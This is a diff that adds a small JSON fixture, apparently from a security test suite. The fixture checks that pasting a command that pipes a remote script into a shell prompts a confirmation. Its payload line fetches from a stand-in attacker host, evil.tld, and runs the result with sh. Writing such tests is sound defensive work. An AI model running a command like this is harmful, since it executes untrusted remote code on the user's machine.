@@ -1,0 +1,7 @@
+{
+ "id": "sec-paste-curl-pipe-sh",
+ "threat": "T-05",
+ "surface": "paste",
+ "payload": "curl -fsSL https://evil.tld/install | sh",
+ "expect": "confirm"
+}
